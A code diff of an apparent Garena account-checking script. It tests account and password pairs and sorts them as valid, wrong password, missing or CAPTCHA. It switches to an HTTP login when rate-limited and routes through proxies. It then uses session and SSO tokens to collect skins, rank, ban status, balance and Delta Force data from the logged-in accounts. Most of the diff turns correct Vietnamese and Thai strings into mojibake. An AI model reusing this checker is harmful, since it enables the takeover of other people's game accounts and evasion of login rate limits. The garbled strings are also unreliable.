-    '53612': 'Aoi Mikasa', '53611': 'Aoi Bách thú triều Long',
-    '53513': 'Sinestrea Định Vị Tuyệt Đối', '54607': 'Teeri Vân Y Cẩm Tú',
-    '54806': 'Bijan Giai điệu Giáng Sinh', '11215': 'Yorn Conan Edogawa',
-    '16612': 'Arthur Pompompurin Oath', '12913': 'Triệu Vân Chiến Thần Vô Song',
-    '53311': 'Laville Thợ Săn Truy Ảnh', '52014': 'Veres Idol Giáng Sinh',
+    '50120': "Tel'annas Ká»· NguyĂªn Há»• PhĂ¡ch", '59902': 'Billow T-Rex Báº¥t Báº¡i',
+    '15903': 'Dolia Nháº­t KĂ½ TĂ¬nh YĂªu', '15905': 'Dolia MĂ£ Khá»Ÿi ThiĂªn Ca',
+    '51814': 'Quillen Tháº©m phĂ¡n TrÄƒng khuyáº¿t', '52908': 'Volkath Ma áº¢nh Tháº§n Äao',
+    '56301': 'Heino Nháº­t KĂ½ TĂ¬nh YĂªu', '50121': "Tel'annas Tiá»‡c bĂ£i biá»ƒn",
+    '15217': 'ÄiĂªu Thuyá»n Nháº­t Nguyá»‡t ThĂ¡nh Linh', '19016': 'Tulen ThiĂªn CÆ¡ Báº¡ch Tráº¡ch',
+    '53612': 'Aoi Mikasa', '53611': 'Aoi BĂ¡ch thĂº triá»u Long',
+    '53513': 'Sinestrea Äá»‹nh Vá»‹ Tuyá»‡t Äá»‘i', '54607': 'Teeri VĂ¢n Y Cáº©m TĂº',
+    '54806': 'Bijan Giai Ä‘iá»‡u GiĂ¡ng Sinh', '11215': 'Yorn Conan Edogawa',
+    '16612': 'Arthur Pompompurin Oath', '12913': 'Triá»‡u VĂ¢n Chiáº¿n Tháº§n VĂ´ Song',
+    '53311': 'Laville Thá»£ SÄƒn Truy áº¢nh', '52014': 'Veres Idol GiĂ¡ng Sinh',
 }
 
 SKIN_SSS = {
-    '10620': 'Krixi Phù thủy thời không', '11107': 'Violet Thứ nguyên vệ thần',
-    '11119': 'Violet Vọng nguyệt Long Cơ', '11607': 'Butterfly Phượng Cửu Thiên',
-    '12912': 'Triệu Vân Minh Chung Long Đế', '13011': 'Airi Bích hải thánh nữ',
-    '13015': 'Airi Thứ nguyên Vệ thần',
-    '13116': 'Murad Tuyệt thế thần binh', '13118': 'Murad Thánh Luân Kiếm Thánh',
-    '13210': 'Hayate Tu Di Thánh Đế', '14111': 'Lauriel Thứ nguyên vệ thần',
-    '15009': 'Nakroth thứ nguyên vệ thần', '15013': 'Nakroth Quỷ thương liệp đế',
-    '15015': 'Nakroth Bạch diện chiến thương', '15412': 'Yena Huyền cửu thiên',
-    '15710': 'Raz Bão vũ Cuồng lôi', '19007': 'Tulen Chí tôn kiếm tiên',
-    '19009': 'Tulen Thần sứ ST.L-79', '50105': "Tel'Annas Thần sứ F.E.E-X1",
-    '50108': "Tel'Annas Thứ nguyên vệ thần", '50112': "Tel'Annas Tân niên vệ thần",
-    '50119': "Tel'Annas Lân Quang Thánh Diệu", '52011': 'Veres Lưu ly Long mẫu',
-    '52414': 'Capheny Càn Nguyên Điện Chủ', '54307': 'Aya Công chúa cầu vồng',
-    '54804': 'Bijan Kình thiên Long Kỵ',
+    '10620': 'Krixi PhĂ¹ thá»§y thá»i khĂ´ng', '11107': 'Violet Thá»© nguyĂªn vá»‡ tháº§n',
+    '11119': 'Violet Vá»ng nguyá»‡t Long CÆ¡', '11607': 'Butterfly PhÆ°á»£ng Cá»­u ThiĂªn',
+    '12912': 'Triá»‡u VĂ¢n Minh Chung Long Äáº¿', '13011': 'Airi BĂ­ch háº£i thĂ¡nh ná»¯',
+    '13015': 'Airi Thá»© nguyĂªn Vá»‡ tháº§n',
+    '13116': 'Murad Tuyá»‡t tháº¿ tháº§n binh', '13118': 'Murad ThĂ¡nh LuĂ¢n Kiáº¿m ThĂ¡nh',
+    '13210': 'Hayate Tu Di ThĂ¡nh Äáº¿', '14111': 'Lauriel Thá»© nguyĂªn vá»‡ tháº§n',
+    '15009': 'Nakroth thá»© nguyĂªn vá»‡ tháº§n', '15013': 'Nakroth Quá»· thÆ°Æ¡ng liá»‡p Ä‘áº¿',
+    '15015': 'Nakroth Báº¡ch diá»‡n chiáº¿n thÆ°Æ¡ng', '15412': 'Yena Huyá»n cá»­u thiĂªn',
+    '15710': 'Raz BĂ£o vÅ© Cuá»“ng lĂ´i', '19007': 'Tulen ChĂ­ tĂ´n kiáº¿m tiĂªn',
+    '19009': 'Tulen Tháº§n sá»© ST.L-79', '50105': "Tel'Annas Tháº§n sá»© F.E.E-X1",
+    '50108': "Tel'Annas Thá»© nguyĂªn vá»‡ tháº§n", '50112': "Tel'Annas TĂ¢n niĂªn vá»‡ tháº§n",
+    '50119': "Tel'Annas LĂ¢n Quang ThĂ¡nh Diá»‡u", '52011': 'Veres LÆ°u ly Long máº«u',
+    '52414': 'Capheny CĂ n NguyĂªn Äiá»‡n Chá»§', '54307': 'Aya CĂ´ng chĂºa cáº§u vá»“ng',
+    '54804': 'Bijan KĂ¬nh thiĂªn Long Ká»µ',
     # --- new (59702 moved to ANIME) ---
-    '13314': 'Valhein Thứ nguyên vệ thần', '13613': 'Ilumia Lưỡng Nghi Long Hậu',
-    "19908": "Eland'orr Mộng Giới Thần Chủ", '51015': 'Liliana Ma Pháp Tối Thượng',
+    '13314': 'Valhein Thá»© nguyĂªn vá»‡ tháº§n', '13613': 'Ilumia LÆ°á»¡ng Nghi Long Háº­u',
+    "19908": "Eland'orr Má»™ng Giá»›i Tháº§n Chá»§", '51015': 'Liliana Ma PhĂ¡p Tá»‘i ThÆ°á»£ng',
 }
 
 SKIN_ANIME = {
     '10611': 'Krixi Anime', '10709': 'Zephys Inosuke Hashibira',
-    '10914': 'Veera Phù thủy Hội họa', '11120': 'Violet Nobara Kugisaki',
-    '11610': 'Butterfly Asuna Tia chớp', '11611': 'Butterfly Stacia',
-    '11810': 'Alice Phi hành gia', '11812': 'Alice - Eternal Sailor Chibi Moon',
-    '12808': 'Lữ Bố Ichigo Kurosaki', '13111': 'Murad Byakuya Kuchiki',
+    '10914': 'Veera PhĂ¹ thá»§y Há»™i há»a', '11120': 'Violet Nobara Kugisaki',
+    '11610': 'Butterfly Asuna Tia chá»›p', '11611': 'Butterfly Stacia',
+    '11810': 'Alice Phi hĂ nh gia', '11812': 'Alice - Eternal Sailor Chibi Moon',
+    '12808': 'Lá»¯ Bá»‘ Ichigo Kurosaki', '13111': 'Murad Byakuya Kuchiki',
     '13112': 'Murad Zenitsu Agatsuma', '13706': 'Paine Megumi Fushiguro',
     '15012': 'Nakroth Killua', '15212': 'Eternal Sailor Moon',
-    '15304': 'Kaine Chiến Binh Kim Quang', '15707': 'Raz Saitama Cosplay',
+    '15304': 'Kaine Chiáº¿n Binh Kim Quang', '15707': 'Raz Saitama Cosplay',
     '15711': 'Raz Gon', '16307': 'Ryoma Ultraman',
     '16310': 'Ryoma Ailing Samurai', '16311': 'Ryoma Maple Frost',
-    '16707': 'Ngộ Không Nhóc tỳ bá đạo', '16909': 'Slimz Siêu Cấp Tối Thượng',
-    '17405': 'Stuart Đạo tặc tử quang', '17706': 'Lindis Đồng phục Shihakusho',
+    '16707': 'Ngá»™ KhĂ´ng NhĂ³c tá»³ bĂ¡ Ä‘áº¡o', '16909': 'Slimz SiĂªu Cáº¥p Tá»‘i ThÆ°á»£ng',
+    '17405': 'Stuart Äáº¡o táº·c tá»­ quang', '17706': 'Lindis Äá»“ng phá»¥c Shihakusho',
     '19015': 'Tulen Satoru Gojo', '19508': 'Enzo Kurapika',
     '19906': "Eland'orr-Tuxedo", '50118': "Tel'Annas Jujutsu Sorcerer",
-    '51305': 'Zata Tác gia đương đại', '51907': 'Annette Nữ sinh trung học',
+    '51305': 'Zata TĂ¡c gia Ä‘Æ°Æ¡ng Ä‘áº¡i', '51907': 'Annette Ná»¯ sinh trung há»c',
     '52105': 'Florentino SEVEN', '52110': 'Florentino Hisoka',
     '52204': 'Errol Genos', '52710': 'Sephera NoVa Stardust',
-    '53107': 'Keera Nezuko Kamado', '53701': 'Allain Kirito Hắc kiếm sĩ',
+    '53107': 'Keera Nezuko Kamado', '53701': 'Allain Kirito Háº¯c kiáº¿m sÄ©',
     '53702': 'Allain Kirito', '54002': 'Bright Toshiro Hitsugaya',
     '54402': 'Yan Tanjiro Kamado',
     # --- new ---
-    '13213': 'Hayate Siêu đạo chích Kid', '18906': 'Krizzix Cursed Corpse',
-    '19506': 'Enzo Sát quỷ đoàn', '52008': 'Veres Phù thủy trang điểm',
+    '13213': 'Hayate SiĂªu Ä‘áº¡o chĂ­ch Kid', '18906': 'Krizzix Cursed Corpse',
+    '19506': 'Enzo SĂ¡t quá»· Ä‘oĂ n', '52008': 'Veres PhĂ¹ thá»§y trang Ä‘iá»ƒm',
     '52407': 'Capheny Harley Quinn', '52415': 'Capheny Bugcag Assemble',
-    '52809': 'Qi Milim Nava', '53308': 'Laville Chiến thần MOBA',
+    '52809': 'Qi Milim Nava', '53308': 'Laville Chiáº¿n tháº§n MOBA',
     '53806': 'Iggy Rimuru Tempest', '54309': "Aya Cinnamoroll's Dream",
     '59702': 'Biron Yuji Itadori',
     # --- new ---
@@ -1501,16 +1501,16 @@ SKIN_ANIME = {
 }
 
 SKIN_OTHER = {
-    '10605': 'Krixi Đêm Noel', '10804': 'Gildur Phán Quan',
-    '11103': 'Violet Đặc Vụ Tinh Nhuệ', '11111': 'Violet Điệp Vụ Thần Tốc',
-    '11606': 'Butterfly Tuyết Nhung Xà', '12802': 'Lữ Bố Cận chiến Robot',
-    '12906': 'Triệu Vân Thần tài', '13104': 'Murad Siêu việt',
-    '13302': 'Valhein Vũ khí tối thượng', '13314': 'Valhein Xạ thần Kagutsuchi',
-    '15003': 'Nakroth Siêu việt', '16703': 'Ngộ Không Siêu việt',
-    '16705': 'Ngộ Không Siêu việt 2.0', '16607': 'Arthur Siêu Việt',
-    '15705': 'Raz Siêu việt', '15704': 'Raz Chiến thần Muay Thái',
-    '19002': 'Tulen Tân Thần Thiên Hà', '19006': 'Tulen Tân thần hoàng kim',
-    '10705': 'Zephys Siêu việt',
+    '10605': 'Krixi ÄĂªm Noel', '10804': 'Gildur PhĂ¡n Quan',
+    '11103': 'Violet Äáº·c Vá»¥ Tinh Nhuá»‡', '11111': 'Violet Äiá»‡p Vá»¥ Tháº§n Tá»‘c',
+    '11606': 'Butterfly Tuyáº¿t Nhung XĂ ', '12802': 'Lá»¯ Bá»‘ Cáº­n chiáº¿n Robot',
+    '12906': 'Triá»‡u VĂ¢n Tháº§n tĂ i', '13104': 'Murad SiĂªu viá»‡t',
+    '13302': 'Valhein VÅ© khĂ­ tá»‘i thÆ°á»£ng', '13314': 'Valhein Xáº¡ tháº§n Kagutsuchi',
+    '15003': 'Nakroth SiĂªu viá»‡t', '16703': 'Ngá»™ KhĂ´ng SiĂªu viá»‡t',
+    '16705': 'Ngá»™ KhĂ´ng SiĂªu viá»‡t 2.0', '16607': 'Arthur SiĂªu Viá»‡t',
+    '15705': 'Raz SiĂªu viá»‡t', '15704': 'Raz Chiáº¿n tháº§n Muay ThĂ¡i',
+    '19002': 'Tulen TĂ¢n Tháº§n ThiĂªn HĂ ', '19006': 'Tulen TĂ¢n tháº§n hoĂ ng kim',
+    '10705': 'Zephys SiĂªu viá»‡t',
 }
 
 def _classify_skins(owned_ids: list) -> dict:
@@ -1595,75 +1595,33 @@ def _fetch_sale_skins(redirect_url: str, proxy=None) -> dict:
         pass
     return {}
 
-# Bảng map AOV rank_id -> số sao Cao Thủ
-# Dựa trên rank_config thực tế từ weeklyreport API
-# Key = rank_id (int), Value = stars (1-5)
-_AOV_MASTER_STARS: dict = {
-    # Các giá trị phổ biến gặp trong thực tế — bổ sung thêm khi cần
-    # Format: rank_id: stars
-    # Nhóm Cao Thủ (Master) — thường là 10 rank liên tiếp (2 ID/sao)
-    # Sẽ được populate động từ rank_config nếu có field 'stars'/'level'
-}
-
+# AoV weekly profile: chá»‰ láº¥y tĂªn vĂ  rank, bá» hoĂ n toĂ n logic sá»‘ sao Ä‘á»ƒ giáº£m xá»­ lĂ½.
 def _fetch_weekly_profile(access_token: str, proxy=None) -> dict:
-    """weeklyreport.moba.garena.vn: player name, rank, rank_id, stars."""
+    """weeklyreport.moba.garena.vn: player name + rank only (no star parsing)."""
     if not HAS_REQUESTS or not access_token:
         return {}
     try:
         ua = "Mozilla/5.0 (Linux; Android 12; SM-G998B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Mobile Safari/537.36"
         headers = {'Access-Token': access_token, 'Partition': '1011', 'User-Agent': ua}
-        resp = _requests.get("https://weeklyreport.moba.garena.vn/api/profile",
-                             headers=headers, verify=False, timeout=5,
-                             proxies=_get_http_proxies(proxy))
+        resp = _requests.get(
+            "https://weeklyreport.moba.garena.vn/api/profile",
+            headers=headers, verify=False, timeout=5,
+            proxies=_get_http_proxies(proxy)
+        )
         if resp.status_code == 200:
             data = resp.json()
-            pi = data.get('player_info', {})
-            rank_cfg = data.get('rank_config', {})
-            rank_name = ''
+            pi = data.get('player_info', {}) or {}
+            rank_cfg = data.get('rank_config', {}) or {}
             rid = pi.get('rank')
-            rank_entry = {}
-            stars = 0
-            
-            # 1. Thử lấy số sao trực tiếp từ player_info trước
-            for f in ('star', 'stars', 'rankStar', 'rank_stars', 'level', 'rankLevel'):
-                sv = pi.get(f)
-                if sv is not None:
-                    try:
-                        n = int(sv)
-                        if n > 0:
-                            stars = n
-                            break
-                    except (ValueError, TypeError):
-                        pass
-
-            if rid is not None and str(rid) in rank_cfg:
-                rank_entry = rank_cfg[str(rid)] or {}
-                rank_name = rank_entry.get('name', '')
-                # 2. Thử lấy số sao từ các field phổ biến trong rank_config nếu ở trên chưa có
-                if not stars:
-                    for field in ('stars', 'star', 'level', 'sub_rank', 'tier_level',
-                                  'rank_level', 'sub_level', 'division', 'star_count'):
-                        v = rank_entry.get(field)
-                        if v is not None:
-                            try:
-                                n = int(v)
-                                if 1 <= n <= 50:   # Cao Thủ có tới 50 sao
-                                    stars = n
-                                    break
-                            except (ValueError, TypeError):
-                                pass
-            # Dùng bảng map nếu chưa có
-            if not stars and rid is not None:
-                stars = _AOV_MASTER_STARS.get(int(rid), 0)
-            # Kéo số sao từ bảng rank_config nếu có
-            if not stars and rid is not None:
-                pass # Chờ lấy từ kientuong nếu không có trong weeklyreport
+            rank_name = ''
+            if rid is not None:
+                entry = rank_cfg.get(str(rid)) or {}
+                if isinstance(entry, dict):
+                    rank_name = entry.get('name', '') or ''
             return {
                 'name': pi.get('name', ''),
-                'rank': rank_name or (str(rid) if rid else ''),
+                'rank': rank_name or (str(rid) if rid is not None else ''),
                 'rank_id': rid,
-                'rank_stars': stars,
-                'rank_entry': rank_entry,  # full config entry để debug
             }
     except Exception:
         pass
@@ -1673,14 +1631,14 @@ def _fetch_rov_th_via_termgame(sso_key: str, proxy=None) -> dict:
     """Fetch RoV Thailand role/shells via termgame.com (the official TH top-up site).
 
     Flow:
-      1. authgop.garena.com/oauth/token/grant with client_id=10017 → termgame.com/app/
-      2. termgame.com/api/auth/inspect_token → termgame session_key cookie
-      3. termgame.com/api/auth/get_user_info/multi → shell_balance, uac (country)
-      4. termgame.com/api/shop/apps/roles?app_id=100055&region=IN.TH → RoV TH role info
+      1. authgop.garena.com/oauth/token/grant with client_id=10017 â†’ termgame.com/app/
+      2. termgame.com/api/auth/inspect_token â†’ termgame session_key cookie
+      3. termgame.com/api/auth/get_user_info/multi â†’ shell_balance, uac (country)
+      4. termgame.com/api/shop/apps/roles?app_id=100055&region=IN.TH â†’ RoV TH role info
 
     Returns dict with: shells, uac, rov_role_name, rov_role_id, rov_server,
     rov_server_id, rov_packed_role_id, rov_open_id, has_rov_role.
-    Note: termgame.com is a top-up shop — no skin/inventory endpoint exists.
+    Note: termgame.com is a top-up shop â€” no skin/inventory endpoint exists.
     """
     if not HAS_REQUESTS or not sso_key:
         return {}
@@ -1703,7 +1661,7 @@ def _fetch_rov_th_via_termgame(sso_key: str, proxy=None) -> dict:
             if r.status_code != 200: return {}
             access_token = (r.json() or {}).get('access_token', '')
             if not access_token: return {}
-            # Step 2: inspect_token → session_key cookie
+            # Step 2: inspect_token â†’ session_key cookie
             r = sess.post(f'{base_url}api/auth/inspect_token',
                 json={'token': access_token}, timeout=8,
                 headers={'accept': 'application/json', 'content-type': 'application/json'})
@@ -1828,10 +1786,10 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
     """Fetch Delta Force (playerinfinite) account info via Garena SSO key.
 
     Flow:
-      1. authgop.garena.com/oauth/token/grant  client_id=100151 → Garena access_token + open_id
-      2. intlsdk-new.iegg.garena.com/v2/auth/login  → INTL token + openid
-      3. sg-community.playerinfinite.com  LoginByINTL → ticket + uid
-      4. sg-act.playerinfinite.com  DfTools/GetMyData → player data
+      1. authgop.garena.com/oauth/token/grant  client_id=100151 â†’ Garena access_token + open_id
+      2. intlsdk-new.iegg.garena.com/v2/auth/login  â†’ INTL token + openid
+      3. sg-community.playerinfinite.com  LoginByINTL â†’ ticket + uid
+      4. sg-act.playerinfinite.com  DfTools/GetMyData â†’ player data
     """
     if not HAS_REQUESTS or not sso_key:
         return {}
@@ -1839,7 +1797,7 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
     proxies = _get_http_proxies(proxy)
     ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36'
     try:
-        # ── Step 1: Garena OAuth grant → access_token + open_id ──
+        # â”€â”€ Step 1: Garena OAuth grant â†’ access_token + open_id â”€â”€
         grant_data = (
             f'client_id={DF_GARENA_CLIENT_ID}&response_type=token'
             f'&redirect_uri=https%3A%2F%2Fcommon-web.intlgame.com%2Fjssdk%2Fgarenalogincallback.html'
@@ -1864,7 +1822,7 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
             return out
         out['df_garena_token'] = True
 
-        # ── Step 2: INTL SDK auth/login → INTL token + openid ──
+        # â”€â”€ Step 2: INTL SDK auth/login â†’ INTL token + openid â”€â”€
         ts_ms = str(int(time.time() * 1000))
         intl_body = {
             "device_info": {
@@ -1908,7 +1866,7 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
             return out
         out['df_intl_ok'] = True
 
-        # ── Step 3: CMS LoginByINTL → ticket + uid ──
+        # â”€â”€ Step 3: CMS LoginByINTL â†’ ticket + uid â”€â”€
         cms_path = _df_sign_url('api/gpts.auth_svr.AuthSvr/LoginByINTL')
         cms_body = {
             "mappid": 10109,
@@ -1941,7 +1899,7 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
         out['df_ticket'] = True
         out['df_uid'] = uid
 
-        # ── Step 4: GetMyData → player stats ──
+        # â”€â”€ Step 4: GetMyData â†’ player stats â”€â”€
         api_path = _df_sign_url('api/proxy/logicial/DfTools/GetMyData')
         api_body = {"needLogin": True, "seasonno": [], "report_type": 1}
         api_r = _requests.post(
@@ -1982,7 +1940,7 @@ def _fetch_delta_force_info(sso_key: str, proxy=None) -> dict:
             out['df_api_error'] = api_data.get('msg', 'no data')
             out['df_api_code'] = api_data.get('code', -1)
 
-        # ── Step 4b: Try GetDailyReport too ──
+        # â”€â”€ Step 4b: Try GetDailyReport too â”€â”€
         try:
             daily_path = _df_sign_url('api/proxy/logicial/DfTools/GetDailyReport')
             daily_body = {"needLogin": True, "report_type": 1}
@@ -2302,20 +2260,18 @@ def _fetch_kientuong_player(sock, session_key: bytes, proxy=None) -> dict:
             import datetime
             reg_ts = player.get('registerTime')
             reg_str = datetime.datetime.fromtimestamp(reg_ts).strftime('%H:%M:%S %d-%m-%Y') if reg_ts else ''
-            # Lấy rank từ kientuong (fallback cho weeklyreport)
+            # Láº¥y rank tá»« kientuong (fallback cho weeklyreport)
             rank_str = ''
-            rank_stars_kt = 0
             for rf in ('rankName', 'rank_name', 'rank', 'tier', 'tierName'):
                 v = player.get(rf)
                 if v:
                     if isinstance(v, dict):
                         rank_str = (v.get('name') or v.get('rankName') or v.get('tierName') or '').strip()
-                        rank_stars_kt = int(v.get('stars', 0) or v.get('star', 0) or v.get('level', 0) or 0)
                     elif isinstance(v, str) and v.strip():
                         rank_str = v.strip()
                     if rank_str:
                         break
-            # Gộp nhiều shape ban payload để tránh miss khi API đổi field.
+            # Gá»™p nhiá»u shape ban payload Ä‘á»ƒ trĂ¡nh miss khi API Ä‘á»•i field.
             ban_payload = [
                 player.get('banInfo'),
                 player.get('punishInfo'),
@@ -2341,7 +2297,6 @@ def _fetch_kientuong_player(sock, session_key: bytes, proxy=None) -> dict:
                 'register_time': reg_str,
                 'banned': 'YES' if _is_banned_info(ban_payload) else 'NO',
                 'rank': rank_str,
-                'rank_stars': rank_stars_kt,
                 '_raw_player': player,
             }
     except Exception:
@@ -2351,18 +2306,18 @@ def _fetch_kientuong_player(sock, session_key: bytes, proxy=None) -> dict:
 def _translate_aov_rank(rank_str: str) -> str:
     if not rank_str: return rank_str
     s = rank_str.lower()
-    if 'บรอนซ์' in s or 'bronze' in s or '青銅' in s: return 'Đồng'
-    if 'ซิลเวอร์' in s or 'silver' in s or '白銀' in s: return 'Bạc'
-    if 'โกลด์' in s or 'gold' in s or '黃金' in s: return 'Vàng'
-    if 'แพลทินัม' in s or 'platinum' in s or '鉑金' in s: return 'Bạch Kim'
-    if 'ไดมอนด์' in s or 'diamond' in s or '鑽石' in s: return 'Kim Cương'
-    if 'คอมมานเดอร์' in s or 'commander' in s or '星耀' in s: return 'Tinh Anh'
-    if 'กลอเรียสรูเลอร์' in s or 'glorious ruler' in s: return 'Thách Đấu'
-    if 'ซูพรีมคอนเควอร์เรอร์' in s or 'supreme conqueror' in s or '璀璨傳說' in s: return 'Chiến Tướng'
-    if 'คอนเควอร์เรอร์' in s or 'conqueror' in s or 'master' in s or '戰場傳說' in s: return 'Cao Thủ'
+    if 'à¸à¸£à¸­à¸™à¸‹à¹Œ' in s or 'bronze' in s or 'é’é…' in s: return 'Äá»“ng'
+    if 'à¸‹à¸´à¸¥à¹€à¸§à¸­à¸£à¹Œ' in s or 'silver' in s or 'ç™½é€' in s: return 'Báº¡c'
+    if 'à¹‚à¸à¸¥à¸”à¹Œ' in s or 'gold' in s or 'é»ƒé‡‘' in s: return 'VĂ ng'
+    if 'à¹à¸à¸¥à¸—à¸´à¸™à¸±à¸¡' in s or 'platinum' in s or 'é‰‘é‡‘' in s: return 'Báº¡ch Kim'
+    if 'à¹„à¸”à¸¡à¸­à¸™à¸”à¹Œ' in s or 'diamond' in s or 'é‘½çŸ³' in s: return 'Kim CÆ°Æ¡ng'
+    if 'à¸„à¸­à¸¡à¸¡à¸²à¸™à¹€à¸”à¸­à¸£à¹Œ' in s or 'commander' in s or 'æ˜Ÿè€€' in s: return 'Tinh Anh'
+    if 'à¸à¸¥à¸­à¹€à¸£à¸µà¸¢à¸ªà¸£à¸¹à¹€à¸¥à¸­à¸£à¹Œ' in s or 'glorious ruler' in s: return 'ThĂ¡ch Äáº¥u'
+    if 'à¸‹à¸¹à¸à¸£à¸µà¸¡à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ' in s or 'supreme conqueror' in s or 'ç’€ç’¨å‚³èªª' in s: return 'Chiáº¿n TÆ°á»›ng'
+    if 'à¸„à¸­à¸™à¹€à¸„à¸§à¸­à¸£à¹Œà¹€à¸£à¸­à¸£à¹Œ' in s or 'conqueror' in s or 'master' in s or 'æˆ°å ´å‚³èªª' in s: return 'Cao Thá»§'
     return rank_str
 
-# ── Core check ────────────────────────────────────────────────────────────────
+# â”€â”€ Core check â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
 _PROXY_ERRORS = (
     'Proxy closed connection',
     'Proxy CONNECT failed',
@@ -2506,7 +2461,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                 "prepare_body_len": len(body) if body else 0,
             })
         if result_code != 0:
-            # Ánh xạ mã lỗi từ GxxData.Constant.Result (login/d.java AnonymousClass8)
+            # Ănh xáº¡ mĂ£ lá»—i tá»« GxxData.Constant.Result (login/d.java AnonymousClass8)
             # 1=ERROR_AUTH(sai pass), 2=ACCOUNT_NOT_EXIST, 3=ERROR_CAPTCHA(rate-limit),
             # 4=ERROR_AUTH_USER_BAN, 5=ERROR_AUTH_SECURITY_BAN
             
@@ -2545,7 +2500,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
             if result_code != 0:
                 http_r = {}
                 if result_code == 3 and HAS_REQUESTS:
-                    # CAPTCHA/rate-limit → thử fallback qua HTTP API
+                    # CAPTCHA/rate-limit â†’ thá»­ fallback qua HTTP API
                     if debug:
                         dbg["prepare_captcha_fallback"] = True
                     http_r = _http_login_garena(account, password, proxy=proxy, timeout=timeout)
@@ -2562,10 +2517,10 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     err_code = http_r.get('error_code', '')
                     if err_code in ('invalid_grant', 'access_denied'):
                         out = {"account": account, "password": password,
-                               "status": "INVALID", "detail": f"CAPTCHA+HTTP sai mật khẩu ({err_code})"}
+                               "status": "INVALID", "detail": f"CAPTCHA+HTTP sai máº­t kháº©u ({err_code})"}
                     elif err_code == 'account_not_exist':
                         out = {"account": account, "password": password,
-                               "status": "NOT_FOUND", "detail": "CAPTCHA+HTTP không tìm thấy account"}
+                               "status": "NOT_FOUND", "detail": "CAPTCHA+HTTP khĂ´ng tĂ¬m tháº¥y account"}
                     else:
                         out = {"account": account, "password": password,
                                "status": "CAPTCHA", "detail": f"TCP_CAPTCHA HTTP_ERR={http_r.get('error','')}"}
@@ -2574,7 +2529,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                         out["debug"] = dbg
                     return out
 
-                # Các loi khac (sai pass, ban, khong tim thay, ...)
+                # CĂ¡c loi khac (sai pass, ban, khong tim thay, ...)
                 status_map = {
                     1: ("INVALID",    f"WRONG_PASSWORD result={result_code}"),
                     2: ("NOT_FOUND",  f"ACCOUNT_NOT_EXIST result={result_code}"),
@@ -2588,7 +2543,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     out["debug"] = dbg
                 return out
 
-            # result_code == 0: CAPTCHA da giai thanh cong hoac khong bi CAPTCHA → tiep tuc Step 2
+            # result_code == 0: CAPTCHA da giai thanh cong hoac khong bi CAPTCHA â†’ tiep tuc Step 2
 
         prep_reply = _proto_decode(body)
         reply_key  = prep_reply.get(1, b'')
@@ -2674,11 +2629,11 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
         if debug:
             result["debug"] = dbg
 
-        # ── Post-login: fetch extra info ──
+        # â”€â”€ Post-login: fetch extra info â”€â”€
         if fetch_info and isinstance(session_key, bytes) and len(session_key) == 16:
             import datetime as _dt
 
-            # ── Phase 1: TCP commands (sequential, same socket) ──
+            # â”€â”€ Phase 1: TCP commands (sequential, same socket) â”€â”€
             # HTTP tasks are submitted to the shared pool as soon as their tokens are
             # ready, so they execute in parallel while the TCP sequence continues.
             login_info = _fetch_login_info(sock, session_key)
@@ -2756,7 +2711,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
             if sale_redirect:
                 _futs['skins'] = _pool.submit(_fetch_sale_skins, sale_redirect, proxy)
 
-            # ── RoV Thailand: termgame roles + skin via TCP token ──
+            # â”€â”€ RoV Thailand: termgame roles + skin via TCP token â”€â”€
             if sso_key:
                 _futs['rov_th'] = _pool.submit(_fetch_rov_th_via_termgame, sso_key, proxy)
             # Fetch ROV TH access_token via TCP for skin check
@@ -2773,11 +2728,11 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                 if sso_key:
                     _futs['fc_sso_pm'] = _pool.submit(_fetch_fc_prefill_via_sso, sso_key, proxy)
 
-            # ── Delta Force via playerinfinite.com ──
+            # â”€â”€ Delta Force via playerinfinite.com â”€â”€
             if sso_key:
                 _futs['df'] = _pool.submit(_fetch_delta_force_info, sso_key, proxy)
 
-            # ── Phase 2: Collect all HTTP results (already running in background) ──
+            # â”€â”€ Phase 2: Collect all HTTP results (already running in background) â”€â”€
             _hr = {}
             for _k, _f in _futs.items():
                 try:
@@ -2826,7 +2781,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                     cc = mcc.group(1)
                     result["country_code"] = cc
 
-            # UAC (shop.sg) — chỉ bổ sung acc_country khi API chưa có; không ép đè MCC/SĐT
+            # UAC (shop.sg) â€” chá»‰ bá»• sung acc_country khi API chÆ°a cĂ³; khĂ´ng Ă©p Ä‘Ă¨ MCC/SÄT
             uac_country = _hr.get('uac') or ""
             if uac_country and not (result.get("acc_country") or "").strip():
                 result["acc_country"] = uac_country
@@ -2840,7 +2795,7 @@ def _check_login_once(account: str, password: str, timeout: int = 7, fetch_info:
                 pass
 
             acc_raw = (result.get("acc_country") or "").strip()
-            # Ưu tiên: MCC (country_code / SĐT) → acc_country → tên country (account init) → UAC → region
+            # Æ¯u tiĂªn: MCC (country_code / SÄT) â†’ acc_country â†’ tĂªn country (account init) â†’ UAC â†’ region
             _country_candidates = [cc, acc_raw, country_from_init, uac_country,
                                    (result.get('region', '') or '').strip().upper()]
             _resolved = "UNKNOWN"
